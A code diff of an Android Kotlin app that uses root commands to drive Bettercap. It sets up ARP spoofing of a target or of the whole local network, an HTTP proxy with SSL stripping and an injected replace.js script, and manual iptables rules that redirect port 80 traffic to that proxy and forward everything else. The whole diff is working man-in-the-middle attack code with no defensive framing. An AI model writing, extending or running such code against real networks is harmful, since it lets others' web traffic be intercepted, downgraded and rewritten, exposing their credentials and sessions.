@@ -615,16 +615,14 @@ class MainActivity : AppCompatActivity() {
             val cp = trySuCommand("export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:\$PATH; mkdir -p /data/local/tmp && cp \"${sf.absolutePath}\" /data/local/tmp/replace.js && chmod 644 /data/local/tmp/replace.js")
             if (!cp.ok) throw RuntimeException("Falha ao copiar replace.js: ${cp.output.trim()}")
 
-            // ip_forward e rp_filter (sem mexer nas regras do Bettercap)
-            trySuCommand("export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:\$PATH; echo 1 > /proc/sys/net/ipv4/ip_forward; echo 0 > /proc/sys/net/ipv4/conf/all/rp_filter; echo 0 > /proc/sys/net/ipv4/conf/default/rp_filter")
-
+            // Mantem redirect false para o Bettercap nao mexer no iptables
             if (!targetIp.isNullOrEmpty()) sendBettercapCommand("set arp.spoof.targets $targetIp") else sendBettercapCommand("set arp.spoof.targets")
             sendBettercapCommand("set arp.spoof.forwarding true")
             sendBettercapCommand("set arp.spoof.internal true")
             sendBettercapCommand("set arp.spoof.fullduplex true")
             sendBettercapCommand("set http.proxy.address 0.0.0.0")
             sendBettercapCommand("set http.proxy.port 8080")
-            sendBettercapCommand("set http.proxy.redirect true")
+            sendBettercapCommand("set http.proxy.redirect false")
             sendBettercapCommand("set http.proxy.script /data/local/tmp/replace.js")
             sendBettercapCommand("set http.proxy.sslstrip true")
             sendBettercapCommand("http.proxy off")
@@ -632,6 +630,23 @@ class MainActivity : AppCompatActivity() {
             sendBettercapCommand("net.probe on")
             sendBettercapCommand("http.proxy on")
             sendBettercapCommand("arp.spoof on")
+
+            // Aplica regras manuais de iptables via su (apenas porta 80)
+            val iface = trySuCommand("export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:\$PATH; ip route 2>/dev/null | awk '/^default/ {print \$5; exit}'").output.trim().ifEmpty { "eth0" }
+            val fw = """
+                export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:${'$'}PATH;
+                echo 1 > /proc/sys/net/ipv4/ip_forward;
+                echo 0 > /proc/sys/net/ipv4/conf/all/rp_filter;
+                echo 0 > /proc/sys/net/ipv4/conf/default/rp_filter;
+                iptables -t nat -D PREROUTING -i $iface -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
+                iptables -t nat -A PREROUTING -i $iface -p tcp --dport 80 -j REDIRECT --to-port 8080;
+                iptables -t nat -D POSTROUTING -o $iface -j MASQUERADE 2>/dev/null || true;
+                iptables -t nat -A POSTROUTING -o $iface -j MASQUERADE;
+                iptables -D FORWARD -j ACCEPT 2>/dev/null || true;
+                iptables -I FORWARD 1 -j ACCEPT;
+            """.trimIndent()
+            val fr = trySuCommand(fw)
+            Log.i(TAG, "fw setup ok=${fr.ok} out=${fr.output.trim()}")
 
             replaceActive = true; replaceMode = mode
             prefs.edit().putBoolean("active", true).putString("mode", mode).apply()
@@ -649,6 +664,15 @@ class MainActivity : AppCompatActivity() {
                 sendBettercapCommand("http.proxy off")
                 sendBettercapCommand("arp.spoof off")
             } catch (_: Throwable) {}
+            // Remove regras manuais
+            val iface = trySuCommand("export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:\$PATH; ip route 2>/dev/null | awk '/^default/ {print \$5; exit}'").output.trim().ifEmpty { "eth0" }
+            val clean = """
+                export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:${'$'}PATH;
+                iptables -t nat -D PREROUTING -i $iface -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
+                iptables -t nat -D POSTROUTING -o $iface -j MASQUERADE 2>/dev/null || true;
+                iptables -D FORWARD -j ACCEPT 2>/dev/null || true;
+            """.trimIndent()
+            trySuCommand(clean)
             replaceActive = false; replaceMode = ""
             prefs.edit().putBoolean("active", false).putString("mode", "").apply()
             runOnUiThread { updateReplaceButtonStateJs(); Toast.makeText(this, "Substituicao desativada", Toast.LENGTH_SHORT).show() }
